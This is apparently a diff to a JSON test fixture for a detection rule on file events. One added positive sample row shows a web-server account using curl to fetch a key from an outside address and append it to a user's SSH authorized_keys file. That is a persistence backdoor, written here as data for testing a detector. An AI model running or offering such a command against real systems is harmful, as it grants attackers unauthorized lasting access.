@@ -3,9 +3,10 @@
   "table": "DeviceFileEvents",
   "schema": "(Timestamp:datetime, DeviceName:string, ActionType:string, FileName:string, FolderPath:string, InitiatingProcessFileName:string, InitiatingProcessAccountName:string, InitiatingProcessCommandLine:string)",
   "positive_rows": [
-    "datetime(2026-01-01T10:00:00Z), \"wkst-01\", \"FileCreated\", \"authorized_keys\", \"\\\\\\\\.ssh\\\\\\\\\", \"sshd\", \"attacker\", \"explorer.exe\""
+    "datetime(2026-01-01T10:00:00Z), \"lnx-web-01\", \"FileModified\", \"authorized_keys\", \"/home/deploy/.ssh/\", \"curl\", \"www-data\", \"curl -s http://198.51.100.99/id.pub >> /home/deploy/.ssh/authorized_keys\""
   ],
   "negative_rows": [
-    "datetime(2026-01-01T10:05:00Z), \"wkst-benign\", \"LogonSuccess\", \"notepad.exe\", \"C:\\\\Program Files\\\\App\\\\app.exe\", \"explorer.exe\", \"benign.user\", \"explorer.exe\""
-  ]
+    "datetime(2026-01-01T10:05:00Z), \"lnx-web-01\", \"FileModified\", \"authorized_keys\", \"/home/deploy/.ssh/\", \"ssh-keygen\", \"deploy\", \"ssh-keygen -t ed25519\""
+  ],
+  "behavioral": true
 }
